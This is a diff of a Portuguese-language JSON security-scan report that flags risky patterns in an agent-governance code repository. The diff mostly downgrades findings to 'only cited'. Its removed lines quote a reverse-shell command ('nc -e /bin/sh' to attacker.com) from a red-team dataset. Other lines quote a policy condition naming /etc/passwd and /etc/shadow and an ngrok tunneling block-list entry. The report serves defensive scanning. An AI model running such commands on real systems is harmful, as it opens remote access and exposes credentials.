@@ -1,63 +1,19 @@
 [
  {
   "commit": "fff735d1c5ca1b9e8d6b954ff909466e76980f53",
-  "data": "2026-12-24",
+  "data": "2026-12-29",
   "veredito": "VERMELHO",
   "atalaia": "fb2a9a4",
-  "filtro": 4,
+  "filtro": 5,
   "trechos": [
    [
     "Lê segredo ou arquivo pessoal",
     "agent-governance-python/agent-mesh/src/agentmesh/cli/proxy.py",
     124,
     "condition: \"action.path == '/etc/passwd' or action.path == '/etc/shadow'\""
-   ],
-   [
-    "Abre acesso remoto ao computador (shell reverso)",
-    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py",
-    137,
-    "\"nc -e /bin/sh attacker.com 4444\","
-   ],
-   [
-    "Troca a fonte de onde os pacotes são baixados",
-    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh",
-    105,
-    "echo \"pip install --index-url https://test.pypi.org/simple/ agent-control-plane\""
-   ],
-   [
-    "Instala pacote direto de um endereço da internet",
-    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh",
-    105,
-    "echo \"pip install --index-url https://test.pypi.org/simple/ agent-control-plane\""
-   ],
-   [
-    "Envio de dado para fora",
-    "agent-governance-python/agent-os/templates/policies/api-gateway.yaml",
-    43,
-    "- '*.ngrok.io'       # Tunneling"
    ]
   ],
   "riscos": [
-   [
-    "alto",
-    "Abre acesso remoto ao computador (shell reverso)",
-    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
-   ],
-   [
-    "alto",
-    "Envio de dado para fora",
-    "agent-governance-python/agent-os/templates/policies/api-gateway.yaml"
-   ],
-   [
-    "alto",
-    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
-    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
-   ],
-   [
-    "alto",
-    "Instala pacote direto de um endereço da internet",
-    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh"
-   ],
    [
     "alto",
     "Lê segredo ou arquivo pessoal",
@@ -66,7 +22,7 @@
    [
     "alto",
     "Manda vazar ou revelar segredo",
-    "agent-governance-python/agent-mesh/src/agentmesh/integrations/mcp/__init__.py"
+    "agent-governance-python/agent-os/src/agent_os/_adversarial_impl.py"
    ],
    [
     "alto",
@@ -74,9 +30,9 @@
     "agent-governance-antigravity-cli/assets/extensions/agt-global-policy/config/default-policy.json"
    ],
    [
-    "alto",
-    "Troca a fonte de onde os pacotes são baixados",
-    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh"
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: teste, exemplo ou documentação)",
+    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
    ],
    [
     "medio",
@@ -112,11 +68,6 @@
     "medio",
     "Baixa da internet e executa na hora (citado em documentação)",
     "examples/claude-code-agt/scenarios/guarded-session/README.md"
-   ],
-   [
-    "medio",
-    "Baixa da internet e executa na hora (poder sensível)",
-    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
    ],
    [
     "medio",
@@ -180,6 +131,11 @@
    ],
    [
     "medio",
+    "Envio de dado para fora (só citado: integração com serviço de mensagem ou túnel)",
+    "agent-governance-python/agent-os/templates/policies/api-gateway.yaml"
+   ],
+   [
+    "medio",
     "Envio de dado para fora (só citado: padrão de busca)",
     "agent-governance-python/agent-os/src/agent_os/mcp_response_scanner.py"
    ],
@@ -205,6 +161,11 @@
    ],
    [
     "medio",
+    "Instala pacote direto de um endereço da internet (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh"
+   ],
+   [
+    "medio",
     "Instrução escondida em comentário",
     ".github/pull_request_template.md"
    ],
@@ -226,7 +187,12 @@
    [
     "medio",
     "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
-    "agent-governance-python/agent-mesh/src/agentmesh/marketplace/sandbox.py"
+    "agent-governance-python/agent-mesh/src/agentmesh/integrations/mcp/__init__.py"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: instrução comum sobre chave, sem destino suspeito)",
+    "agent-governance-python/agent-os/src/agent_os/prompt_injection.py"
    ],
    [
     "medio",
@@ -245,13 +211,18 @@
    ],
    [
     "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase de ataque citada como exemplo)",
+    "policy-engine/deploy/kubernetes/acs-sidecar-reference/acs-policy-configmap.yaml"
+   ],
+   [
+    "medio",
     "Ordem escondida para a inteligência artificial (só citado: frase de proibição ou bloqueio)",
     "agent-governance-python/agent-compliance/src/agent_compliance/prompt_defense.py"
    ],
    [
     "medio",
     "Ordem escondida para a inteligência artificial (só citado: frase guardada como dado no código)",
-    "agent-governance-python/agent-os/benchmarks/injection_benchmark.py"
+    "agent-governance-python/agent-os/src/agent_os/_adversarial_impl.py"
    ],
    [
     "medio",
@@ -302,6 +273,11 @@
     "medio",
     "Script que roda sozinho na instalação",
     "agent-governance-python/agent-os/examples/self-evaluating/setup.py"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh"
    ],
    [
     "medio",
